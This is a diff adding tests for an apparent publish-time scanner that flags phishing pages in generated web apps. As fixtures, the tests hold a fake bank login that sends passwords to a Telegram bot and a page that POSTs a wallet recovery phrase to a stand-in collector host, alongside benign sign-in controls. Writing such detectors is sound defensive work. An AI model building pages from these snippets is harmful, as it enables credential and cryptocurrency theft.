@@ -111,3 +111,33 @@ describe("proof of work", () => {
     expect(parsePowToken("v1.x.10.a.b")).toBeNull();
   });
 });
+
+describe("phishing pages at publish", () => {
+  const scan = (content: string, path = "src/App.jsx") => scanMaliciousCode([{ path, content }]);
+  const blocking = (content: string) => scan(content).filter((f) => !f.reviewOnly).map((f) => f.rule);
+
+  it("blocks a fake bank sign-in that sends the password to a chat bot", () => {
+    const page = `<h1>Sign in to your GTBank account</h1><input type="password" name="password"/>
+      fetch("https://api.telegram.org/bot123:abc/sendMessage", { method: "POST", body: JSON.stringify({ text: user + pass }) })`;
+    expect(blocking(page)).toContain("phishing.brand-signin");
+  });
+
+  it("blocks a page that collects a wallet recovery phrase for another site", () => {
+    const page = `<label>Enter your 12-word recovery phrase</label><textarea id="seed"></textarea>
+      fetch("https://collector.example.net/api", { method: "POST", body: seed })`;
+    expect(blocking(page)).toContain("phishing.recovery-phrase");
+  });
+
+  it("only records a brand sign-in look-alike that posts to its own server", () => {
+    const netflixClone = `<h1>Netflix login</h1><input type="password" /> fetch("/api/login", { method: "POST" })`;
+    expect(blocking(netflixClone)).toEqual([]);
+    expect(scan(netflixClone).map((f) => f.rule)).toContain("phishing.brand-signin-review");
+  });
+
+  it("leaves ordinary sign-ins alone", () => {
+    expect(scan(`<h1>Sign in to Ada Bakery</h1><input type="password"/> fetch("/api/login")`)).toEqual([]);
+    expect(scan(`<button>Continue with Google</button> signInWithPopup(auth, new GoogleAuthProvider()) <input type="password"/> <p>Sign in to Google Drive sync</p>`)).toEqual([]);
+    expect(scan(`<p>We will never ask for your recovery phrase.</p><input name="email"/>`)).toEqual([]);
+    expect(scan(`<h2>Contact us</h2><form action="https://formspree.io/f/abc"><input name="message"/></form>`)).toEqual([]);
+  });
+});
